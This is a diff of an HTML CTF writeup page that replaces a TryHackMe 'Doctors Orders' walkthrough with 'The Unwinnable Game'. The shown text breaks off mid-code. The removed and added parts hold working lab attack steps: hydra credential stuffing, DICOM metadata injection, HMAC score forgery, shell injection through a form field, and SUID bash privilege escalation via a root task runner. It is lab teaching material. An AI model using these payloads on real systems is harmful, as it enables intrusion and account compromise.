@@ -3,14 +3,11 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>SQ3: Doctors Orders — THM Sidequests 2026 Writeup</title>
-<meta name="description" content="TryHackMe Sidequests 2026 writeup: trace a blackmailer through a fake town's social sites, crack a reused password, steal a DICOM AE title from a coerced screenshot, turn C-STORE metadata into a shell, and abuse a root tar wildcard for the root flag.">
+<title>SQ1: The Unwinnable Game — THM Sidequests 2026 Writeup</title>
+<meta name="description" content="TryHackMe Sidequests 2026 writeup: forge a client-side HMAC score, exploit command injection in a file-recovery endpoint, derive a deterministic operator password, and abuse an insecure maintenance runner to get root.">
 <meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
 <meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
-<meta property="og:title" content="SQ3: Doctors Orders — THM Sidequests 2026 Writeup">
-<meta property="og:description" content="OSINT, a reused password, a leaked AE title, DICOM C-STORE command injection, and tar wildcard privesc.">
-<meta property="og:image" content="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714618181">
-<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714552132">
+<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930">
 <script>
 (function(){ try{ var t=localStorage.getItem('aoc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
 </script>
@@ -84,7 +81,6 @@ img,svg{display:block}a{color:inherit}
 .iconcell{display:flex;width:48px;align-items:center;justify-content:center;border:0;border-left:1px solid var(--line);color:var(--muted);background:none;cursor:pointer;text-decoration:none;transition:background-color .12s,color .12s}
 .iconcell:hover{background:var(--invert-bg);color:var(--invert-fg)}
 .iconcell svg{width:16px;height:16px}
-.cell-mobile{display:flex}@media(min-width:768px){.cell-mobile{display:none}}
 .cell-burger{display:flex}@media(min-width:1024px){.cell-burger{display:none}}
 .cell-burger.open{background:var(--invert-bg);color:var(--invert-fg)}
 .hdr-cta{height:100%;padding:8px 20px;border:0;border-left:1px solid var(--line)}
@@ -154,7 +150,6 @@ section{position:relative}
 .showcase-bar{display:flex;align-items:center;justify-content:space-between;gap:16px;border-bottom:1px solid var(--line);padding:8px 24px}@media(min-width:768px){.showcase-bar{padding:8px 40px}}
 .showcase-stage{position:relative;background:var(--bg-sunken);padding:28px 24px}@media(min-width:768px){.showcase-stage{padding:48px 40px}}
 .pipeline-box{max-width:960px;margin:0 auto;border:1px solid var(--line);background:var(--bg);padding:28px}@media(min-width:768px){.pipeline-box{padding:36px}}
-.room-banner{width:100%;max-width:960px;margin:0 auto 24px;border:1px solid var(--line);display:block}
 .pipeline-grid{display:grid;gap:1px;background:var(--line);border:1px solid var(--line);margin-top:20px}
 @media(min-width:768px){.pipeline-grid{grid-template-columns:repeat(5,1fr)}}
 .pcell{background:var(--bg);padding:18px}
@@ -232,15 +227,13 @@ footer{border-top:1px solid var(--line)}
 <header class="hdr">
   <div class="hdr-in">
     <div class="hdr-left">
-      <a class="brand-cell" href="aocsidequest2026.html" aria-label="Sidequests 2026 Hub">
-        <img src="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714552132" alt="TryHackMe Sidequests 2026 SQ3 icon">
-        <span class="hud">Sidequests 2026 · SQ3</span>
+      <a class="brand-cell" href="../aocsidequest2026.html" aria-label="Sidequests 2026 Hub">
+        <img src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 icon">
+        <span class="hud">Sidequests 2026 · SQ1</span>
       </a>
       <nav class="mainnav" aria-label="Main">
         <ul>
-          <li><a class="navlink" href="aocsidequest2026.html"><span>Sidequests Hub</span></a></li>
-          <li><a class="navlink" href="tryhackme.html"><span>THM Walkthroughs</span></a></li>
-          <li><a class="navlink" href="CTFs.html"><span>CTFs</span></a></li>
+          <li><a class="navlink" href="../aocsidequest2026.html"><span>Sidequests Hub</span></a></li>
           <li><a class="navlink" href="#highlights"><span>Concepts</span></a></li>
           <li><a class="navlink" href="#walkthrough"><span>Walkthrough</span></a></li>
           <li><a class="navlink" href="#chain"><span>Exploit Chain</span></a></li>
@@ -250,7 +243,7 @@ footer{border-top:1px solid var(--line)}
     </div>
     <div class="hdr-right">
       <div class="right-cluster">
-          <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/sq3-doctors-orders-4dtbmvsp" target="_blank" rel="noopener">Launch Room</a>
+          <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch Room</a>
         </div>
         <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
       <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false">
@@ -262,16 +255,14 @@ footer{border-top:1px solid var(--line)}
 
 <div class="mmenu" id="mmenu" hidden>
   <nav aria-label="Mobile">
-    <a class="mlink" href="aocsidequest2026.html">Sidequests Hub</a>
-    <a class="mlink" href="tryhackme.html">THM Walkthroughs</a>
-    <a class="mlink" href="CTFs.html">CTFs</a>
+    <a class="mlink" href="../aocsidequest2026.html">Sidequests Hub</a>
     <a class="mlink" href="#highlights">Concepts</a>
     <a class="mlink" href="#walkthrough">Walkthrough</a>
     <a class="mlink" href="#chain">Exploit Chain</a>
     <a class="mlink" href="#answers"><span class="chip">Flags</span></a>
   </nav>
   <div class="mmenu-spacer"></div>
-  <a class="mmenu-cta" href="https://tryhackme.com/room/sq3-doctors-orders-4dtbmvsp" target="_blank" rel="noopener">Launch TryHackMe Room</a>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch TryHackMe Room</a>
 </div>
 
 <main id="main">
@@ -282,8 +273,8 @@ footer{border-top:1px solid var(--line)}
       <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
       <div class="eyebrow">
         <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Doctors Orders</p>
-          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ3 Writeup</p>
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>The Unwinnable Game</p>
+          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ1 Writeup</p>
         </div>
       </div>
 
@@ -292,16 +283,16 @@ footer{border-top:1px solid var(--line)}
           <img src="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714618181" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
         </div>
         <div class="app-badge" data-reveal>
-          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714552132" alt="TryHackMe Sidequests 2026 SQ3 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
           <div class="app-name-row">
-            <span class="num-pill">SQ3</span>
-            <span class="app-wordmark">Doctors <span>Orders</span></span>
+            <span class="num-pill">SQ1</span>
+            <span class="app-wordmark">Unwinnable<span>Game</span></span>
           </div>
         </div>
 
-        <h1 data-reveal>A blackmailed doctor, <span class="app-hl">a leaked AE title</span>.</h1>
+        <h1 data-reveal>Nobody beats the <span class="app-hl">Yeti's</span> game.</h1>
         <p class="hero-sub" data-reveal>
-          Sheriff Hashley can't work out what's wrong with Dr. Will. The answer is scattered across a fake town's social sites — a bragging forum user, a reused password, and a private message thread that hands over the clinic's DICOM credentials. From there, a C-STORE request writes a shell.
+          The Unwinnable Game is the start of Sidequests 2026 — a Bandit Yeti whack-a-mole game that can't be won honestly. Forge the client-side signature, break into the relay through command injection, and ride a deterministic password straight to root.
         </p>
 
         <div class="hero-actions" data-reveal>
@@ -314,27 +305,27 @@ footer{border-top:1px solid var(--line)}
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
               <span>Copy First Flag</span>
             </button>
-            <a class="btn btn-outline" href="https://tryhackme.com/room/sq3-doctors-orders-4dtbmvsp" target="_blank" rel="noopener">
+            <a class="btn btn-outline" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
               TryHackMe Room
             </a>
           </div>
-          <p class="hud faint">OSINT &middot; Credential Reuse &middot; DICOM &middot; C-STORE Injection &middot; tar Wildcard</p>
+          <p class="hud faint">HMAC Forgery &middot; Command Injection &middot; Deterministic Creds &middot; Insecure Task Runner &middot; Root</p>
           <div class="share">
             <span class="hud share-label">Share</span>
             <button class="btn btn-share" id="copyRoomBtn" type="button">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
               <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
             </button>
-            <a class="btn btn-share" href="https://tryhackme.com/room/sq3-doctors-orders-4dtbmvsp" target="_blank" rel="noopener">THM</a>
+            <a class="btn btn-share" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">THM</a>
           </div>
         </div>
       </div>
 
       <figure class="showcase">
         <div class="showcase-bar">
-          <figcaption class="hud faint">Cypher Creek &rarr; Hayward Family Clinic &middot; Attack Summary</figcaption>
-          <p class="hud faint">osint &rarr; ae title &rarr; shell &rarr; root</p>
+          <figcaption class="hud faint">Cypher Stream Relay &middot; Attack Summary</figcaption>
+          <p class="hud faint">relay &rarr; operator &rarr; root</p>
         </div>
         <div class="showcase-stage">
           <span aria-hidden="true" class="tick tick-in-tl"></span>
@@ -342,32 +333,32 @@ footer{border-top:1px solid var(--line)}
           <span aria-hidden="true" class="tick tick-in-bl"></span>
           <span aria-hidden="true" class="tick tick-in-br"></span>
           <div class="pipeline-box">
-            <p class="hud app-hl">Six-Stage Compromise &middot; forum &rarr; PeakBook &rarr; Orthanc &rarr; root</p>
+            <p class="hud app-hl">Five-Stage Compromise &middot; relay (uid 1001) &rarr; operator (uid 1002) &rarr; root</p>
             <div class="pipeline-grid">
               <div class="pcell">
-                <p class="hud faint">01 &middot; OSINT</p>
-                <p class="v">RidgeRunner_84</p>
-                <p>Town Cryer, Trekkie and Handle Hunter all point to the same person.</p>
+                <p class="hud faint">01 · Secret</p>
+                <p class="v">game.js</p>
+                <p>HMAC key shipped to the client, lets any score be signed.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">02 &middot; Crack</p>
-                <p class="v">Cherrypie1991</p>
-                <p>A bakery post and a "word + year" habit crack the private social network.</p>
+                <p class="hud faint">02 · RCE</p>
+                <p class="v">/api/recover</p>
+                <p>Household field dropped straight into a shell command.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">03 &middot; Leak</p>
-                <p class="v">AE title</p>
-                <p>Ben Dit's blackmail thread extracts a console screenshot from Dr. Will.</p>
+                <p class="hud faint">03 · Creds</p>
+                <p class="v">keygen.py</p>
+                <p>Operator password = sha256(hostname + fixed salt)[:16].</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">04 &middot; Inject</p>
-                <p class="v">InstitutionName</p>
-                <p>A crafted DICOM C-STORE lands in an unquoted shell command.</p>
+                <p class="hud faint">04 · Runner</p>
+                <p class="v">cron (root)</p>
+                <p>Executes any file operator drops in its maintenance queue.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">05 &middot; Escalate</p>
-                <p class="v">tar *</p>
-                <p>A root cron expands the orthanc-writable archive one filename at a time.</p>
+                <p class="hud faint">05 · Root</p>
+                <p class="v">SUID bash</p>
+                <p>Dropped script sets the SUID bit &rarr; <code>bash -p</code>.</p>
               </div>
             </div>
           </div>
@@ -384,7 +375,7 @@ footer{border-top:1px solid var(--line)}
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
-          <p class="hud faint rhs">OSINT, DICOM and Privilege Boundaries</p>
+          <p class="hud faint rhs">Web App &amp; Linux Privesc Fundamentals</p>
         </div>
       </div>
 
@@ -395,33 +386,33 @@ footer{border-top:1px solid var(--line)}
       <ol class="grid-3">
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
-          <h3>Your Posts Are the Wordlist</h3>
-          <p>Every public post is a seed: a favourite dessert, a dog's name, a year. A small mangling rule turns a town forum into a credential-stuffing list.</p>
+          <h3>Client-Side Trust</h3>
+          <p>Any secret shipped in JavaScript — <code>SCORE_SECRET</code> included — is public the moment it reaches the browser.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
-          <h3>AE Titles Are Access Gates</h3>
-          <p>A DICOM AE title is not a secret by design, but it is the gate the PACS checks first. A photographed console hands over the exact string.</p>
+          <h3>HMAC Signatures</h3>
+          <p>A valid signature only proves possession of the key, not that the score was earned honestly — if the key leaks, so does the win.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
-          <h3>C-STORE Is a Write Primitive</h3>
-          <p>A DCMTK <code>storescp</code> accepts an image over C-STORE without authentication. When it runs a command per received file, metadata becomes input to a shell.</p>
+          <h3>OS Command Injection</h3>
+          <p>User input concatenated into a shell string lets <code>;</code>, <code>|</code>, and <code>$()</code> chain arbitrary commands onto the intended one.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
-          <h3>Metadata Is Untrusted Input</h3>
-          <p><code>InstitutionName</code> was concatenated into <code>os.execute</code>. A single semicolon in a routine header field turns a routine upload into remote code execution.</p>
+          <h3>Deterministic Secrets</h3>
+          <p>Deriving a password from <code>hash(hostname + fixed_salt)</code> means it never changes across re-deployments — "no state to lose" also means no entropy to protect.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
-          <h3>Accepted Is Not Supported</h3>
-          <p>C-FIND, C-GET and C-MOVE can all negotiate successfully and still abort on the first query. The C-STORE-only fingerprint is the real clue.</p>
+          <h3>Insecure Task Runners</h3>
+          <p>A root-owned process that blindly executes anything an unprivileged account drops into a watched folder is a privilege-escalation primitive in disguise.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
-          <h3>tar Wildcard Injection</h3>
-          <p><code>tar czf out.tgz *</code> inside an attacker-writable directory lets filenames become options. <code>--checkpoint-action=exec</code> runs as the cron owner.</p>
+          <h3>SUID Abuse</h3>
+          <p>Setting the SUID bit on <code>/bin/bash</code> from a root context, then running <code>bash -p</code>, keeps the effective UID at root in the shell.</p>
         </li>
       </ol>
     </div>
@@ -435,7 +426,7 @@ footer{border-top:1px solid var(--line)}
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
-          <p class="hud faint rhs">OSINT &middot; DICOM &middot; Linux</p>
+          <p class="hud faint rhs">AttackBox &middot; Cypher Stream Relay</p>
         </div>
       </div>
 
@@ -446,202 +437,132 @@ footer{border-top:1px solid var(--line)}
       <div class="walk-grid">
         <article class="wcard" data-reveal>
           <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Recon</span></div>
-          <h3>Map the Town and Its Services</h3>
+          <h3>Pull the Game's Source</h3>
           <p>
-            The box exposes SSH (public-key only), a <strong>gunicorn</strong> portal on <span class="inline-code">8080</span>, and an unusual <span class="inline-code">DICOM</span> listener on <span class="inline-code">11112</span>. The portal is a fake 2000s town site: <strong>The Town Cryer</strong> forum, <strong>PeakBook</strong>, <strong>Trekkie</strong>, a gazette, a library, and a handle-search tool.
+            <span class="inline-code">curl</span> the relay's <span class="inline-code">/static/game.js</span>. It hardcodes <strong>SCORE_SECRET</strong> and posts <span class="inline-code">{score, sig}</span> to <span class="inline-code">/api/score</span> — the comment in <span class="inline-code">app.py</span> even says the leak is the point.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">OSINT</span></div>
-          <h3>Find the Watcher</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Forge the win</span></div>
+          <h3>Sign a Winning Score</h3>
           <p>
-            <span class="inline-code">RidgeRunner_84</span> posts about the quiet end of Clinic Road and what he sees in unclosed blinds. Handle Hunter cross-references him to <strong>Trekkie</strong>, where night-time GPS tracks hug the clinic, and to <strong>PeakBook</strong>, a private network.
+            Compute <span class="inline-code">HMAC-SHA256(SCORE_SECRET, "100")</span> locally, then POST it straight to <span class="inline-code">/api/score</span> with <span class="inline-code">curl -c cookies.txt</span> so the winning session is saved for every request after.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">Crack</span></div>
-          <h3>Turn Posts into a Password</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">First flag</span></div>
+          <h3>Open the Vault</h3>
           <p>
-            The forum's password-manager thread explains the town's habit: a loved word plus a year. RidgeRunner's bakery post gives the word <strong>cherrypie</strong>. Mangle it with years and stuff <span class="inline-code">/peakbook/</span> — the hit is <strong>RidgeRunner_84 : Cherrypie1991</strong>.
+            Replay the saved cookie against <span class="inline-code">/vault</span>. The page drops the first flag and exposes a <strong>file recovery</strong> form that POSTs a <span class="inline-code">household</span> value to <span class="inline-code">/api/recover</span>.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">Pivot</span></div>
-          <h3>Read the Blackmail Thread</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">RCE</span></div>
+          <h3>Inject Into the Recovery Script</h3>
           <p>
-            The account's real name is <strong>Ben Dit</strong>. His inbox contains a coercion thread with <strong>Dr Will Wellby</strong>: patient records are the leverage, and the doctor is told to photograph the X-ray console's <span class="inline-code">Configuration &rarr; DICOM &rarr; Destinations</span> screen in full.
+            <span class="inline-code">app.py</span> builds <span class="inline-code">"/opt/cypher-stream/recover.sh " + household</span> and runs it with <span class="inline-code">shell=True</span>. Appending <span class="inline-code">; id</span> or <span class="inline-code">| id</span> to <span class="inline-code">household</span> executes as <strong>relay</strong> (uid 1001).
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">AE title</span></div>
-          <h3>Steal the DICOM Credentials</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Loot &amp; notes</span></div>
+          <h3>Grab Flags &amp; Read History</h3>
           <p>
-            The attachment is a <strong>RadiantView Modality Console v4.2</strong> screenshot. It names the County PACS (Orthanc), the Called AE title <span class="inline-code">CCPACS7QK2XM4RT9</span>, the clinic's Calling AE <span class="inline-code">HAYWRD_XR1</span>, and the DICOM port.
+            Use the injection to <span class="inline-code">cat</span> <strong>user.txt</strong> and <strong>flag_enum.txt</strong>, then <span class="inline-code">.bash_history</span> — it shows a previous session running <span class="inline-code">keygen.py</span> and <span class="inline-code">su operator</span>.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">PACS</span></div>
-          <h3>Break In with C-STORE</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">Deterministic creds</span></div>
+          <h3>Derive the Operator Password</h3>
           <p>
-            C-ECHO is accepted from the unregistered Calling AE. C-FIND negotiates, then aborts — the signature of a <span class="inline-code">storescp</span> receiver that only accepts C-STORE. That push primitive is the way in.
+            <span class="inline-code">keygen.py</span> builds the password as <span class="inline-code">sha256(hostname + "ransommit-cypher-2026")[:16]</span>. Grab the hostname over the injection, then compute the same digest locally.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">User flag</span></div>
-          <h3>Inject Through InstitutionName</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">Pivot</span></div>
+          <h3>Become Operator, Drop a Payload</h3>
           <p>
-            A Secondary Capture object with a shell payload in <span class="inline-code">InstitutionName</span> is dropped straight into an unquoted command. The callback lands as <strong>orthanc</strong> (uid 116), and <span class="inline-code">/var/lib/orthanc/user.txt</span> yields the first flag.
+            Pipe the derived password into <span class="inline-code">su operator -c '...'</span> through the injection to copy a one-line script (<span class="inline-code">chmod u+s /bin/bash</span>) into <span class="inline-code">/home/operator/maintenance/</span>.
           </p>
         </article>
         <article class="wcard" data-reveal>
           <div class="wcard-head"><span class="hud app-hl">Step 08</span><span class="hud faint">Root</span></div>
-          <h3>Poison the Backup Cron</h3>
+          <h3>Let Root Run It For You</h3>
           <p>
-            A root cron runs <span class="inline-code">backup-archive.sh</span>: <span class="inline-code">tar czf ... *</span> inside the orthanc-writable archive directory. Two filenames become tar options, and <span class="inline-code">--checkpoint-action=exec=sh exploit.sh</span> copies the root flag out as root.
+            <span class="inline-code">relay-maintenance-runner.py</span> runs as root and executes anything owned by operator in that folder. Seconds later <span class="inline-code">/bin/bash</span> is SUID — <span class="inline-code">bash -p</span> reads <strong>root.txt</strong> and <strong>operator.txt</strong>.
           </p>
         </article>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">OSINT &middot; Wordlist, Mangling and PeakBook</span>
-          <button class="copy-btn" type="button" data-copy-target="osint-code">Copy</button>
+          <span class="hud">Forge &amp; Submit a Winning Score</span>
+          <button class="copy-btn" type="button" data-copy-target="forge-code">Copy</button>
         </div>
-        <pre id="osint-code"><span class="cmt"># harvest the public forum, then mangle the town's own clue:
-# "a word you love plus a year"</span>
-<span class="prompt">$</span> cewl -d 2 -m 3 --with-numbers --lowercase \
-       http://&lt;TARGET&gt;:8080/towncryer -w halfway-words.txt
+        <pre id="forge-code"><span class="cmt"># sign a round-number score with the leaked client-side secret</span>
+<span class="prompt">$</span> SIG=$(python3 -c "
+import hmac, hashlib
+secret = 'yeti-loves-round-numbers'
+score = '100'
+print(hmac.new(secret.encode(), score.encode(), hashlib.sha256).hexdigest())
+")
 
-<span class="cmt"># "cherrypie" comes from RidgeRunner_84's bakery post
-# (and the old cabin dog he named after it)</span>
-<span class="prompt">$</span> echo "cherrypie" &gt; rr_seed.txt
-<span class="prompt">$</span> hashcat --force -r year.rule rr_seed.txt --stdout | sort -u &gt; rr_mangled.txt
-
-<span class="cmt"># credential stuffing against the private social network</span>
-<span class="prompt">$</span> hydra -l RidgeRunner_84 -P rr_mangled.txt &lt;TARGET&gt; -s 8080 -f \
-       http-post-form "/peakbook/:login=^USER^&amp;password=^PASS^:Incorrect email/username or password"
-<span class="cmt"># -&gt; RidgeRunner_84 : Cherrypie1991</span></pre>
+<span class="cmt"># submit it and save the winning session cookie</span>
+<span class="prompt">$</span> curl -s -c cookies.txt -X POST http://TARGET:31337/api/score \
+    -H "Content-Type: application/json" \
+    -d "{\"score\": 100, \"sig\": \"$SIG\"}"
+{"message":"That's... not supposed to happen.","ok":true,"won":true}</pre>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">PeakBook &middot; The Blackmail Thread and the AE Title</span>
-          <button class="copy-btn" type="button" data-copy-target="peakbook-code">Copy</button>
+          <span class="hud">Command Injection &rarr; Loot &amp; Hostname</span>
+          <button class="copy-btn" type="button" data-copy-target="inj-code">Copy</button>
         </div>
-        <pre id="peakbook-code"><span class="cmt"># Ben Dit -> Dr Will Wellby (PeakBook inbox)</span>
-Ben Dit:  You keep that imaging system talking to me, and your patients'
-          blood work stays off the town forum. Simple.
+        <pre id="inj-code"><span class="cmt"># confirmed RCE as uid 1001 (relay)</span>
+<span class="prompt">$</span> curl -s -b cookies.txt -X POST http://TARGET:31337/api/recover \
+    -H "Content-Type: application/x-www-form-urlencoded" \
+    --data-urlencode "household=test; id"
+uid=1001(relay) gid=1001(relay) groups=1001(relay)
 
-Ben Dit:  Go to the X-ray console. Open Configuration -&gt; DICOM -&gt;
-          Destinations. There's an entry for the County PACS ...
-          Photograph the whole screen. Don't crop anything. Tonight.
-
-Dr Will:  I opened the screen you said and photographed the whole thing.
-          [attachment: RadiantView Modality Console v4.2]
-
-<span class="cmt"># what the screenshot gives you</span>
-Called AE Title  : CCPACS7QK2XM4RT9
-Calling AE Title : HAYWRD_XR1
-Destination      : County PACS (Orthanc) : 4242
-Local device     : XR-ROOM-1</pre>
+<span class="cmt"># pull the loot that feeds the next stage</span>
+<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /home/relay/user.txt"
+<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /opt/cypher-stream/flag_enum.txt"
+<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /opt/cypher-stream/keygen.py"
+<span class="prompt">$</span> curl ... --data-urlencode "household=test; hostname"
+tryhackme-2404</pre>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">DICOM Recon &middot; C-ECHO Works, C-FIND Aborts</span>
-          <button class="copy-btn" type="button" data-copy-target="dicom-code">Copy</button>
+          <span class="hud">Deterministic Password &rarr; Operator &rarr; SUID Root</span>
+          <button class="copy-btn" type="button" data-copy-target="priv-code">Copy</button>
         </div>
-        <pre id="dicom-code"><span class="cmt"># no authentication: an arbitrary Calling AE is accepted</span>
-<span class="prompt">$</span> echoscu -v -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 -to 8 &lt;TARGET&gt; 11112
-I: Association Accepted
-I: Received Echo Response (Status: 0x0000 - Success)
+        <pre id="priv-code"><span class="cmt"># keygen.py: password = sha256(hostname + ROTATION_SALT)[:16]</span>
+<span class="prompt">$</span> python3 -c "
+import hashlib
+hostname = 'tryhackme-2404'
+salt = 'ransommit-cypher-2026'
+print(hashlib.sha256((hostname + salt).encode()).hexdigest()[:16])
+"
+88986b5ea2e6d9c5
 
-<span class="cmt"># C-FIND negotiates, then the peer aborts on the first query</span>
-<span class="prompt">$</span> findscu -v -P -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 \
-         -k 0008,0052=PATIENT -k 0010,0010= &lt;TARGET&gt; 11112
-E: 0006:0317 Peer aborted Association
+<span class="cmt"># base64 a tiny payload to sidestep quoting through curl -> shell -> su</span>
+<span class="prompt">$</span> PAYLOAD=$(echo -e '#!/bin/bash\nchmod u+s /bin/bash' | base64 -w0)
 
-<span class="cmt"># that signature is a DCMTK storescp receiver: C-STORE only.
-# the way in is a push, not a pull.</span></pre>
-      </div>
+<span class="cmt"># write it into operator's watched maintenance folder via su</span>
+<span class="prompt">$</span> curl -s -b cookies.txt -X POST http://TARGET:31337/api/recover \
+    -H "Content-Type: application/x-www-form-urlencoded" \
+    --data-urlencode "household=test; mkdir -p /tmp/x; echo $PAYLOAD | base64 -d > /tmp/x/pwn.sh; \
+      echo 88986b5ea2e6d9c5 | su operator -c 'cp /tmp/x/pwn.sh /home/operator/maintenance/pwn.sh && \
+      chmod +x /home/operator/maintenance/pwn.sh'"
 
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Craft the DICOM &middot; Command Injection in InstitutionName</span>
-          <button class="copy-btn" type="button" data-copy-target="inject-code">Copy</button>
-        </div>
-        <pre id="inject-code"><span class="cmt"># pydicom Secondary Capture object; payload in InstitutionName (0008,0080)</span>
-<span class="prompt">&gt;&gt;&gt;</span> from pydicom.dataset import FileDataset, FileMetaDataset
-<span class="prompt">&gt;&gt;&gt;</span> from pydicom.uid import generate_uid, SecondaryCaptureImageStorage, ExplicitVRLittleEndian
-<span class="prompt">&gt;&gt;&gt;</span> meta = FileMetaDataset()
-<span class="prompt">&gt;&gt;&gt;</span> meta.MediaStorageSOPClassUID = SecondaryCaptureImageStorage
-<span class="prompt">&gt;&gt;&gt;</span> meta.MediaStorageSOPInstanceUID = generate_uid()
-<span class="prompt">&gt;&gt;&gt;</span> meta.TransferSyntaxUID = ExplicitVRLittleEndian
-<span class="prompt">&gt;&gt;&gt;</span> ds = FileDataset("inj.dcm", {}, file_meta=meta, preamble=b"\0" * 128)
-<span class="prompt">&gt;&gt;&gt;</span> ds.SOPClassUID = SecondaryCaptureImageStorage
-<span class="prompt">&gt;&gt;&gt;</span> ds.SOPInstanceUID = meta.MediaStorageSOPInstanceUID
-<span class="prompt">&gt;&gt;&gt;</span> ds.StudyInstanceUID = generate_uid()
-<span class="prompt">&gt;&gt;&gt;</span> ds.SeriesInstanceUID = generate_uid()
-<span class="prompt">&gt;&gt;&gt;</span> ds.Modality = "OT"
-<span class="prompt">&gt;&gt;&gt;</span> ds.PatientName = "Test^Patient"
-<span class="prompt">&gt;&gt;&gt;</span> ds.PatientID = "TEST001"
-<span class="prompt">&gt;&gt;&gt;</span> ds.Rows, ds.Columns = 8, 8
